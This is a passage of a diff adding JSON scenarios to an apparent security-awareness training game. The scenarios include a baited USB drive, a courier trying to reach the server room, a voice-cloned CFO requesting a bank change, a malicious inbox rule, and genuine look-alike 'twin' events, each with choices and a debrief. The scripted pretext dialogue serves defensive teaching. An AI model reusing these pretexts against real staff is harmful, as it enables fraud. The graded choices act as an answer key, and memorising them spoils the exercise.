+              "replyTo": "",
+              "subject": "USB drive",
+              "body": "A grey USB drive lies on the floor by the washrooms near the lift. A printed label reads: Salary review {{now.fiscal_quarter}} – Confidential.",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "label.text",
+                "label": "Label",
+                "value": "Salary review {{now.fiscal_quarter}} – Confidential"
+              },
+              {
+                "key": "verify.1",
+                "label": "Lost property log (reception)",
+                "value": "No USB drive reported lost today."
+              },
+              {
+                "key": "verify.2",
+                "label": "Service desk, 555-0100",
+                "value": "Found drives come to us unopened; we check them on a separate machine."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "label.text",
+                "find": "Confidential",
+                "note": "No owner's name, only a label that invites a look."
+              }
+            ],
+            "records": [],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              },
+              {
+                "name": "Reception",
+                "number": "555-0110"
+              }
+            ],
+            "files": [
+              {
+                "name": "Salary review",
+                "size": "32 GB",
+                "folder": "/",
+                "kind": "removable media"
+              }
+            ],
+            "verify": [
+              {
+                "who": "it",
+                "says": "Thanks for bringing it straight here. We'll check it away from the network."
+              }
+            ],
+            "actions": [
+              {
+                "id": "plug-mine",
+                "control": "world.plug.in",
+                "arg": "my-pc",
+                "choiceKey": "a",
+                "label": "Plug into my PC",
+                "lines": []
+              },
+              {
+                "id": "plug-spare",
+                "control": "world.plug.in",
+                "arg": "spare-pc",
+                "choiceKey": "b",
+                "label": "Try the spare PC",
+                "lines": []
+              },
+              {
+                "id": "take-it",
+                "control": "world.takeTo.it",
+                "arg": "",
+                "choiceKey": "c",
+                "label": "Take to IT",
+                "lines": []
+              },
+              {
+                "id": "hand-it",
+                "control": "world.hand.over",
+                "arg": "it",
+                "choiceKey": "c",
+                "label": "Hand it over",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Plug it into my PC to find the owner.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Plug it into the spare PC in the printer bay first.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Take it to IT unopened and hand it over.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "finance-ceo-wire-request-twin",
+      "slot": null,
+      "record": {
+        "id": "finance-ceo-wire-request-twin",
+        "isAttack": false,
+        "difficulty": "medium",
+        "title": "The confidential retainer",
+        "debrief": "Real: the sender was {{org.domain}} and PAY-7731 was approved by {{people.cfo.first_name}} in the payments app. Habit: pay through the approved request, as you did.",
+        "setting": "{{now.weekday}}, 10:40. Month-end payments are queued.",
+        "message": "The CEO asks you to pay a law firm's retainer today.",
+        "beats": [
+          {
+            "when": "10:40",
+            "host": "pc.mail",
+            "medium": "PC_EMAIL",
+            "trigger": "Computer",
+            "notification": "{{people.ceo.full_name}} — Halden & Pryce retainer",
+            "artifact": {
+              "from": "{{people.ceo.full_name}}",
+              "replyTo": "",
+              "subject": "Halden & Pryce retainer",
+              "body": "Hi {{player.first_name}},\n\nI'm finalising a confidential acquisition with outside counsel. Please send the $48,500 retainer to Halden & Pryce LLP today; their letter with the account details is attached.\n\nKeep this between you, me and {{people.cfo.first_name}} until it's announced.\n\n{{people.ceo.first_name}}",
+              "finePrint": "",
+              "attachment": "Halden_Pryce_engagement_letter.pdf",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "sender.address",
+                "label": "Sender address",
+                "value": "{{people.ceo.email_local}}@{{org.domain}}"
+              },
+              {
+                "key": "letter.phone",
+                "label": "Engagement letter: contact",
+                "value": "Halden & Pryce LLP · accounts 555-0127"
+              },
+              {
+                "key": "verify.1",
+                "label": "Payments app (bookmark)",
+                "value": "PAY-7731: Halden & Pryce LLP retainer, $48,500. Approved by {{people.cfo.full_name}} 10:00."
+              },
+              {
+                "key": "verify.2",
+                "label": "Chat with {{people.cfo.first_name}}",
+                "value": "{{people.cfo.first_name}}: Yes, I approved PAY-7731 this morning."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "sender.address",
+                "find": "{{org.domain}}",
+                "note": "The company's own domain."
+              }
+            ],
+            "records": [
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "payments",
+                "title": "Payments",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://pay.{{org.domain}}/"
+                  }
+                ]
+              },
+              {
+                "app": "work",
+                "table": "payments",
+                "id": "PAY-7731",
+                "title": "Halden & Pryce LLP retainer",
+                "status": "Approved",
+                "fields": [
+                  {
+                    "key": "amount",
+                    "value": "$48,500"
+                  },
+                  {
+                    "key": "approver",
+                    "value": "{{people.cfo.full_name}}"
+                  }
+                ],
+                "actions": [
+                  {
+                    "key": "release",
+                    "value": "Release PAY-7731"
+                  }
+                ]
+              },
+              {
+                "app": "work",
+                "table": "payments",
+                "id": "new-payment",
+                "title": "New payment",
+                "status": "Draft",
+                "fields": [],
+                "actions": [
+                  {
+                    "key": "submit",
+                    "value": "Create a payment"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "{{people.cfo.full_name}}",
+                "number": "{{people.cfo.phone}}"
+              },
+              {
+                "name": "Halden & Pryce LLP (vendor master)",
+                "number": "555-0127"
+              }
+            ],
+            "verify": [
+              {
+                "who": "cfo",
+                "says": "Yes, that's ours. Release PAY-7731."
+              }
+            ],
+            "actions": [
+              {
+                "id": "report",
+                "control": "mail.report",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Report",
+                "lines": []
+              },
+              {
+                "id": "block",
+                "control": "mail.block",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Block sender",
+                "lines": []
+              },
+              {
+                "id": "release",
+                "control": "work.action",
+                "arg": "PAY-7731.release",
+                "choiceKey": "b",
+                "label": "Release PAY-7731",
+                "lines": []
+              },
+              {
+                "id": "reply",
+                "control": "mail.reply.send",
+                "arg": "done",
+                "choiceKey": "b",
+                "label": "Done, released.",
+                "lines": []
+              },
+              {
+                "id": "pay",
+                "control": "work.action",
+                "arg": "new-payment.submit",
+                "choiceKey": "c",
+                "label": "Create a payment",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Report the email and block the sender.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Release PAY-7731 and reply that it's done.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Create a new payment from the letter's details.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "finance-card-fraud-text-twin",
+      "slot": null,
+      "record": {
+        "id": "finance-card-fraud-text-twin",
+        "isAttack": false,
+        "difficulty": "low",
+        "title": "The charge you did make",
+        "debrief": "Real: the expense app showed your 09:40 venue deposit, and the text pointed to the number on your card. Habit: check your own records, then answer, as you did.",
+        "setting": "{{now.weekday}}, 10:50. Your personal phone buzzes on the desk.",
+        "message": "A card-fraud text about a large purchase.",
+        "beats": [
+          {
+            "when": "10:50",
+            "host": "mobile.sms",
+            "medium": "SMS",
+            "trigger": "Phone",
+            "notification": "555-0118 — {{org.name}} Corporate Card: Did you make a $2,480.00 purchase?",
+            "artifact": {
+              "from": "555-0118",
+              "replyTo": "",
+              "subject": "",
+              "body": "{{org.name}} Corporate Card: Did you make a $2,480.00 purchase at HALL & HEARTH VENUES with card ending 8820? Reply YES or NO. If not, call the number on the back of your card.",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "555-0118",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "verify.1",
+                "label": "Expense app",
+                "value": "EXP-5520: Hall & Hearth Venues, $2,480.00, {{now.weekday}} 09:40 (offsite deposit)."
+              },
+              {
+                "key": "verify.2",
+                "label": "Card issuer, number on the back of your card",
+                "value": "Yes, we sent that alert; reply YES if it was you."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "body",
+                "find": "back of your card",
+                "note": "No number of its own to call."
+              }
+            ],
+            "records": [
+              {
+                "app": "work",
+                "table": "expenses",
+                "id": "EXP-5520",
+                "title": "Hall & Hearth Venues",
+                "status": "Pending receipt",
+                "fields": [
+                  {
+                    "key": "amount",
+                    "value": "$2,480.00"
+                  }
+                ],
+                "actions": [
+                  {
+                    "key": "attachReceipt",
+                    "value": "Add receipt"
+                  }
+                ]
+              },
+              {
+                "app": "work",
+                "table": "cards",
+                "id": "card-8820",
+                "title": "Corporate card ending 8820",
+                "status": "Active",
+                "fields": [],
+                "actions": [
+                  {
+                    "key": "freeze",
+                    "value": "Freeze card"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "Card issuer (back of card)",
+                "number": "555-0118"
+              }
+            ],
+            "verify": [
+              {
+                "who": "finance",
+                "says": "That's your offsite deposit. Attach the receipt."
+              }
+            ],
+            "actions": [
+              {
+                "id": "report",
+                "control": "sms.report",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Report text",
+                "lines": []
+              },
+              {
+                "id": "block",
+                "control": "sms.block",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Block number",
+                "lines": []
+              },
+              {
+                "id": "reply-no",
+                "control": "sms.reply.send",
+                "arg": "NO",
+                "choiceKey": "b",
+                "label": "NO",
+                "lines": []
+              },
+              {
+                "id": "freeze",
+                "control": "work.action",
+                "arg": "card-8820.freeze",
+                "choiceKey": "b",
+                "label": "Freeze card",
+                "lines": []
+              },
+              {
+                "id": "reply-yes",
+                "control": "sms.reply.send",
+                "arg": "YES",
+                "choiceKey": "c",
+                "label": "YES",
+                "lines": []
+              },
+              {
+                "id": "receipt",
+                "control": "work.action",
+                "arg": "EXP-5520.attachReceipt",
+                "choiceKey": "c",
+                "label": "Add receipt",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Report the text and block the number.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Reply NO and freeze the card.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Reply YES and attach the receipt.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "universal-courier-server-room",
+      "slot": "E",
+      "record": {
+        "id": "universal-courier-server-room",
+        "isAttack": true,
+        "difficulty": "medium",
+        "title": "The part for the server closet",
+        "debrief": "Tell: no ticket and no booked delivery behind a confident courier. Lever: helpfulness. Habit: deliveries stop at reception; check the visitor log and call IT on the directory number, not the slip. Real case: in 2026 the FBI warned that Silent Ransom Group sent people into offices to steal data.",
+        "setting": "{{now.weekday}}, 11:00. You are near the glass door to the lift landing.",
+        "message": "A courier at the glass door has a delivery for IT.",
+        "beats": [
+          {
+            "when": "11:00",
+            "host": "lobbyDoor",
+            "medium": "DOOR_VISITOR",
+            "trigger": "Door",
+            "notification": "Someone is at the glass door to the lift landing",
+            "artifact": {
+              "from": "",
+              "replyTo": "",
+              "subject": "Delivery for IT",
+              "body": "A courier holds up a box and a delivery slip.",
+              "finePrint": "",
+              "attachment": "Delivery slip",
+              "senderPhoneOrHandle": "555-0172",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "Marco Vela",
+              "jobTitle": "Courier, Birchstone Logistics",
+              "appearance": "Hi-vis vest, handheld scanner, a small box marked 'Network part – fragile'.",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "slip",
+                "label": "Delivery slip",
+                "value": "Birchstone Logistics · INC-48213 · Deliver to: server room · Contact 555-0172"
+              },
+              {
+                "key": "verify.1",
+                "label": "Visitor log",
+                "value": "No courier or IT delivery booked today."
+              },
+              {
+                "key": "verify.2",
+                "label": "IT ticket page",
+                "value": "No ticket INC-48213."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "slip",
+                "find": "server room",
+                "note": "Deliveries go to reception, never past the door."
+              },
+              {
+                "field": "slip",
+                "find": "INC-48213",
+                "note": "Check the number on the IT ticket page."
+              }
+            ],
+            "records": [
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "it-tickets",
+                "title": "IT tickets",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://support.{{org.domain}}/"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              },
+              {
+                "name": "Reception",
+                "number": "555-0110"
+              }
+            ],
+            "dialogue": {
+              "start": "d1",
+              "nodes": [
+                {
+                  "id": "d1",
+                  "speaker": "Marco",
+                  "text": "Hi! Delivery for IT, a replacement network part. Ticket INC-48213. They said drop it in the server room.",
+                  "replies": [
+                    {
+                      "text": "Let's take it down to reception.",
+                      "action": "walk"
+                    },
+                    {
+                      "text": "Which ticket was that again?",
+                      "next": "d2"
+                    },
+                    {
+                      "text": "Sure, come through. It's on the left.",
+                      "action": "hold"
+                    }
+                  ]
+                },
+                {
+                  "id": "d2",
+                  "speaker": "Marco",
+                  "text": "INC-48213. I've got two more drops, so if you could badge me in, I'll be two minutes.",
+                  "replies": [
+                    {
+                      "text": "I'll ring the number on your slip.",
+                      "action": "dial-slip"
+                    },
+                    {
+                      "text": "OK, follow me.",
+                      "action": "hold"
+                    },
+                    {
+                      "text": "Let's go down to reception.",
+                      "action": "walk"
+                    }
+                  ]
+                }
+              ]
+            },
+            "verify": [],
+            "actions": [
+              {
+                "id": "hold",
+                "control": "world.door.hold",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Hold the door open",
+                "lines": [
+                  "Marco: Cheers! Server room's this way, yeah?"
+                ]
+              },
+              {
+                "id": "walk",
+                "control": "world.walk.reception",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Go to reception",
+                "lines": [
+                  "Marco: Fine, but I've got two more drops."
+                ]
+              },
+              {
+                "id": "shut",
+                "control": "world.door.close",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Shut the door",
+                "lines": []
+              },
+              {
+                "id": "dial-slip",
+                "control": "phone.dial",
+                "arg": "5550172",
+                "choiceKey": "c",
+                "label": "Call 555-0172",
+                "lines": [
+                  "Dispatch: Yep, that's our driver. Just let him up, thanks."
+                ]
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Hold the door and show the courier to the server closet.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Keep the door shut and walk them to reception.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Call the contact number on the delivery slip.",
+                "reaction": "Ringing…"
+              }
+            ]
+          },
+          {
+            "when": "+3m",
+            "host": "npc.approach",
+            "medium": "NPC_DIALOGUE",
+            "trigger": "Meeting",
+            "notification": "Marco catches up with you at reception",
+            "artifact": {
+              "from": "",
+              "replyTo": "",
+              "subject": "At reception",
+              "body": "Reception is busy with a visitor. Marco holds the box out to you.",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "Marco Vela",
+              "jobTitle": "Courier, Birchstone Logistics",
+              "appearance": "Hi-vis vest, handheld scanner, a small box marked 'Network part – fragile'.",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "verify.1",
+                "label": "Visitor log",
+                "value": "No courier or IT delivery booked today."
+              },
+              {
+                "key": "verify.2",
+                "label": "Service desk, 555-0100",
+                "value": "No ticket INC-48213 and no part on order."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "body",
+                "find": "box",
+                "note": "No ticket, no booking, and still it must reach the server closet."
+              }
+            ],
+            "records": [],
+            "contacts": [
+              {
+                "name": "Service Desk",
+                "number": "555-0100"
+              }
+            ],
+            "dialogue": {
+              "start": "r1",
+              "nodes": [
+                {
+                  "id": "r1",
+                  "speaker": "Marco",
+                  "text": "It has to be in the server room by twelve or their outage drags on. Can you sign and take it up?",
+                  "replies": [
+                    {
+                      "text": "Fine, I'll take it up myself.",
+                      "action": "carry"
+                    },
+                    {
+                      "text": "Reception will hold it for IT.",
+                      "action": "leave"
+                    },
+                    {
+                      "text": "I'll sign, and IT can collect it from me.",
+                      "action": "sign"
+                    }
+                  ]
+                }
+              ]
+            },
+            "verify": [
+              {
+                "who": "it",
+                "says": "We haven't ordered anything. Please keep the box at reception."
+              }
+            ],
+            "actions": [
+              {
+                "id": "leave",
+                "control": "world.parcel.leaveReception",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Leave at reception",
+                "lines": []
+              },
+              {
+                "id": "back",
+                "control": "world.walk.away",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Head back upstairs",
+                "lines": []
+              },
+              {
+                "id": "carry",
+                "control": "world.parcel.carryIt",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Carry it upstairs myself",
+                "lines": []
+              },
+              {
+                "id": "sign",
+                "control": "world.parcel.sign",
+                "arg": "",
+                "choiceKey": "c",
+                "label": "Sign and keep it for IT",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Leave it at reception and head back up.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Carry the parcel up to the server closet myself.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Sign for it and keep it at my desk for IT.",
+                "reaction": ""
+              }
+            ],
+            "condition": {
+              "after": "previous",
+              "choiceKeys": [
+                "b"
+              ]
+            }
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "finance-cfo-voice-escrow",
+      "slot": "C",
+      "record": {
+        "id": "finance-cfo-voice-escrow",
+        "isAttack": true,
+        "difficulty": "high",
+        "title": "The escrow agent changed banks",
+        "debrief": "Tell: none on the call; voice and caller ID were faked. Lever: authority. Habit: confirm any bank change by calling back on the directory number. Real case: Arup lost $25 million after a deepfake video call with its 'CFO' (2024); the FBI warns of AI voice cloning (2024).",
+        "setting": "{{now.weekday}}, 11:15. You own the payment queue today.",
+        "message": "The CFO calls about a payment that's already approved.",
+        "beats": [
+          {
+            "when": "11:15",
+            "host": "deskPhone",
+            "medium": "PHONE_CALL",
+            "trigger": "Phone",
+            "notification": "Incoming call: {{people.cfo.full_name}}",
+            "artifact": {
+              "from": "{{people.cfo.full_name}}",
+              "replyTo": "",
+              "subject": "",
+              "body": "",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "{{people.cfo.phone}}",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "{{people.cfo.full_name}}",
+              "jobTitle": "CFO (as heard)",
+              "appearance": "Voice only. Sounds exactly like {{people.cfo.first_name}}.",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "caller",
+                "label": "Caller ID",
+                "value": "{{people.cfo.full_name}} · {{people.cfo.phone}}"
+              },
+              {
+                "key": "verify.1",
+                "label": "Deal room: PAY-7744",
+                "value": "No bank-change letter from the escrow agent in the deal room."
+              },
+              {
+                "key": "verify.2",
+                "label": "{{people.cfo.first_name}}'s directory line, {{people.cfo.phone}} (you dial)",
+                "value": "{{people.cfo.first_name}}: I haven't called you today. Don't change anything."
+              }
+            ],
+            "inspect": [],
+            "records": [
+              {
+                "app": "work",
+                "table": "payments",
+                "id": "PAY-7744",
+                "title": "Acquisition escrow",
+                "status": "Approved",
+                "fields": [
+                  {
+                    "key": "amount",
+                    "value": "$186,000"
+                  },
+                  {
+                    "key": "beneficiary",
+                    "value": "Escrow agent, account ending 2291"
+                  }
+                ],
+                "actions": [
+                  {
+                    "key": "changeBeneficiary",
+                    "value": "Update beneficiary"
+                  },
+                  {
+                    "key": "hold",
+                    "value": "Hold PAY-7744"
+                  },
+                  {
+                    "key": "cancel",
+                    "value": "Cancel PAY-7744"
+                  },
+                  {
+                    "key": "requestSecondApproval",
+                    "value": "Send for approval"
+                  },
+                  {
+                    "key": "releaseNow",
+                    "value": "Release it now myself"
+                  }
+                ]
+              },
+              {
+                "app": "work",
+                "table": "documents",
+                "id": "deal-room",
+                "title": "Deal room: acquisition closing",
+                "status": "Open",
+                "fields": [
+                  {
+                    "key": "latest upload",
+                    "value": "No bank-change letter"
+                  }
+                ]
+              }
+            ],
+            "contacts": [
+              {
+                "name": "{{people.cfo.full_name}}",
+                "number": "{{people.cfo.phone}}"
+              }
+            ],
+            "dialogue": {
+              "start": "v1",
+              "nodes": [
+                {
+                  "id": "v1",
+                  "speaker": "{{people.cfo.first_name}} (as heard)",
+                  "text": "{{player.first_name}}, it's {{people.cfo.first_name}}. I'm about to board. The escrow agent on PAY-7744 changed banks; can you update the beneficiary?",
+                  "replies": [
+                    {
+                      "text": "Which bank are they moving to?",
+                      "next": "v2"
+                    },
+                    {
+                      "text": "Sure, send me the new details.",
+                      "next": "v3"
+                    },
+                    {
+                      "text": "I'll check with you on your directory line.",
+                      "next": "v4"
+                    }
+                  ]
+                },
+                {
+                  "id": "v2",
+                  "speaker": "{{people.cfo.first_name}} (as heard)",
+                  "text": "Northbay Trust, account ending 6610. The letter's in the deal room. It has to settle by three or the closing slips.",
+                  "replies": [
+                    {
+                      "text": "OK, updating PAY-7744 now.",
+                      "action": "update"
+                    },
+                    {
+                      "text": "I'll hold it until I confirm.",
+                      "action": "hold"
+                    },
+                    {
+                      "text": "What number can I reach you on?",
+                      "next": "v4"
+                    }
+                  ]
+                },
+                {
+                  "id": "v3",
+                  "speaker": "{{people.cfo.first_name}} (as heard)",
+                  "text": "Northbay Trust, account ending 6610. Can you do it while I'm on the line?",
+                  "replies": [
+                    {
+                      "text": "I'll hold it and call you back.",
+                      "action": "hold"
+                    },
+                    {
+                      "text": "Give me a number to call you back on.",
+                      "next": "v4"
+                    },
+                    {
+                      "text": "Done in a minute.",
+                      "action": "update"
+                    }
+                  ]
+                },
+                {
+                  "id": "v4",
+                  "speaker": "{{people.cfo.first_name}} (as heard)",
+                  "text": "I'm heading to the gate. Call or message me if you need to, but it has to settle by three.",
+                  "replies": [
+                    {
+                      "text": "I'll call your usual number.",
+                      "action": "hangup"
+                    },
+                    {
+                      "text": "I'll hold it for now.",
+                      "action": "hold"
+                    },
+                    {
+                      "text": "I'll update it for you then.",
+                      "action": "update"
+                    }
+                  ]
+                },
+                {
+                  "id": "bye",
+                  "speaker": "{{people.cfo.first_name}} (as heard)",
+                  "text": "Thanks. Speak in a second.",
+                  "replies": []
+                }
+              ]
+            },
+            "verify": [
+              {
+                "who": "cfo",
+                "says": "That wasn't me. Keep PAY-7744 on hold and report it."
+              }
+            ],
+            "actions": [
+              {
+                "id": "update",
+                "control": "work.action",
+                "arg": "PAY-7744.changeBeneficiary",
+                "choiceKey": "a",
+                "label": "Update beneficiary",
+                "lines": []
+              },
+              {
+                "id": "hold",
+                "control": "work.action",
+                "arg": "PAY-7744.hold",
+                "choiceKey": "b",
+                "label": "Hold PAY-7744",
+                "lines": []
+              },
+              {
+                "id": "hangup",
+                "control": "phone.hangup",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Hang up",
+                "lines": []
+              },
+              {
+                "id": "ask-ap",
+                "control": "chat.reply.send",
+                "arg": "thread:ap-team",
+                "choiceKey": "c",
+                "label": "Can someone second-approve PAY-7744?",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Update the beneficiary on PAY-7744 while the CFO waits.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Hold PAY-7744 and hang up to call the CFO back.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Ask an AP colleague to second-approve the change.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "finance-supplier-qr-remittance-twin",
+      "slot": null,
+      "record": {
+        "id": "finance-supplier-qr-remittance-twin",
+        "isAttack": false,
+        "difficulty": "medium",
+        "title": "The remittance you have to scan",
+        "debrief": "Real: the sender matched the customer master and AR showed the payment received. Habit: match it in the AR app; skip the QR code, as you did.",
+        "setting": "{{now.weekday}}, 11:30. You're matching incoming customer payments.",
+        "message": "A customer's remittance advice with a PDF.",
+        "beats": [
+          {
+            "when": "11:30",
+            "host": "pc.mail",
+            "medium": "PC_EMAIL",
+            "trigger": "Computer",
+            "notification": "Harborstone Advisory Accounts — Remittance advice INV-20417",
+            "artifact": {
+              "from": "Harborstone Advisory Accounts",
+              "replyTo": "",
+              "subject": "Remittance advice INV-20417",
+              "body": "Hello,\n\nPlease find attached our remittance advice for your invoice INV-20417. To view the payment breakdown, scan the code with your phone and sign in with your work email.\n\nKind regards,\nAccounts Payable\nHarborstone Advisory",
+              "finePrint": "",
+              "attachment": "Remittance_INV-20417.pdf",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "sender.address",
+                "label": "Sender address",
+                "value": "ap@harborstone.example.com"
+              },
+              {
+                "key": "qr.target",
+                "label": "QR code target",
+                "value": "https://portal.harborstone.example.com/remit/INV-20417"
+              },
+              {
+                "key": "verify.1",
+                "label": "Customer master (bookmark)",
+                "value": "Harborstone Advisory: ap@harborstone.example.com (no other addresses)"
+              },
+              {
+                "key": "verify.2",
+                "label": "Accounts receivable app",
+                "value": "INV-20417: payment received {{now.weekday}} 09:50. Awaiting match."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "sender.address",
+                "find": "harborstone.example.com",
+                "note": "The customer's domain in the customer master."
+              }
+            ],
+            "records": [
+              {
+                "app": "browser",
+                "table": "bookmarks",
+                "id": "customer-master",
+                "title": "Customer master",
+                "status": "Company",
+                "fields": [
+                  {
+                    "key": "url",
+                    "value": "https://ar.{{org.domain}}/customers"
+                  }
+                ]
+              },
+              {
+                "app": "work",
+                "table": "invoices",
+                "id": "INV-20417",
+                "title": "Harborstone Advisory invoice",
+                "status": "Payment received",
+                "fields": [
+                  {
+                    "key": "amount",
+                    "value": "$12,840"
+                  }
+                ],
+                "actions": [
+                  {
+                    "key": "reconcile",
+                    "value": "Match payment"
+                  }
+                ]
+              }
+            ],
+            "contacts": [],
+            "verify": [
+              {
+                "who": "finance",
+                "says": "Yes, that one's real. Match it in AR."
+              }
+            ],
+            "actions": [
+              {
+                "id": "report",
+                "control": "mail.report",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Report",
+                "lines": []
+              },
+              {
+                "id": "block",
+                "control": "mail.block",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Block sender",
+                "lines": []
+              },
+              {
+                "id": "reconcile",
+                "control": "work.action",
+                "arg": "INV-20417.reconcile",
+                "choiceKey": "b",
+                "label": "Match payment",
+                "lines": []
+              },
+              {
+                "id": "thanks",
+                "control": "mail.reply.send",
+                "arg": "thanks",
+                "choiceKey": "b",
+                "label": "Thanks, got it.",
+                "lines": []
+              },
+              {
+                "id": "scan",
+                "control": "qr.open",
+                "arg": "",
+                "choiceKey": "c",
+                "label": "Scan the QR code",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Report the email and block the sender.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Match INV-20417 and thank the customer.",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Scan the code and sign in to see the breakdown.",
+                "reaction": ""
+              }
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "eventId": "finance-admin-pc-alert",
+      "slot": "F",
+      "record": {
+        "id": "finance-admin-pc-alert",
+        "isAttack": true,
+        "difficulty": "high",
+        "title": "The rule you didn't make",
+        "debrief": "Tell: a mail rule or a file you didn't create, after an earlier slip. Lever: habit. Habit: turn off what you didn't set up and tell the service desk. Real case: attackers hide replies with inbox rules (MITRE T1564.008); Huntress found such rules behind vendor invoice fraud.",
+        "setting": "{{now.weekday}}, 11:40. You are back at your desk before lunch.",
+        "message": "A notice pops up on your PC.",
+        "beats": [
+          {
+            "when": "11:40",
+            "host": "pc.mail",
+            "medium": "PC_EMAIL",
+            "trigger": "Computer",
+            "notification": "Mail — A new inbox rule was added to your mailbox",
+            "artifact": {
+              "from": "{{org.name}} Mail",
+              "replyTo": "",
+              "subject": "A new inbox rule was added to your mailbox",
+              "body": "A rule named \"Statements\" was added to your mailbox.\n\nIt moves messages from *@vendor-primary.example.com to Statements.\n\n[View rule]   [Keep rule]   [Turn off rule]",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "supportingData": [
+              {
+                "key": "rule.created",
+                "label": "Rule details: created by",
+                "value": "You, 10:02, from a mobile browser"
+              },
+              {
+                "key": "verify.1",
+                "label": "IT announcements (bookmark)",
+                "value": "No mailbox changes announced this week."
+              },
+              {
+                "key": "verify.2",
+                "label": "Service desk, 555-0100 (you dial)",
+                "value": "We see a sign-in with your password from a home line at 10:01. That rule isn't ours."
+              }
+            ],
+            "inspect": [
+              {
+                "field": "rule.created",
+                "find": "You, 10:02",
+                "note": "You didn't make it; you were matching payments at 10:02."
+              }
+            ],
+            "records": [
+              {
+                "app": "work",
+                "table": "mail_rules",
+                "id": "rule-stmt",
+                "title": "Statements",
+                "status": "On",
+                "fields": [
+                  {
+                    "key": "moves",
